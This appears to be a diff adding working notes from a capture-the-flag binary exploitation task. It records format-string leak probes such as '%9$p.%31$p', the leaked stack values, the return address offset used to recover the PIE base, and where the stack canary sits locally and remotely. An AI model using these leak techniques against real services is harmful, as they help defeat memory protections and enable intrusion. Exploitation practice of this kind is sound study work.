@@ -1,0 +1,13 @@
+Local format-string stack scan (canary observed at position 31 locally).
+
+Example run with "%9$p.%31$p":
+  0. 0x5a8ac3a6c7eb.0x97bb5a6203584b00  (no note)
+  -> ret = base + 0x17eb, canary full value with low byte 0x00
+
+Four-order local scan (positions 6..20):
+  0. 0x1.0x16604ce00.0x7ffd363c14a0.0x6274b31137eb.0x7ffd363c1550  (no note)
+  1. 0x72812642a601.0x7ffd363c1590.0x7ffd363c15d8.0x126658000.0x6274b311376b  (no note)
+  2. 0x7ffd363c1510.0x72812667ad46.(nil).0xaaa472fc08d8d0cc.0x7ffd363c15d8  (no note)
+
+Position 9 is the show_board return address (PIE base + 0x17eb).
+Locally the full canary was at position 31; remotely it moved to position 29.
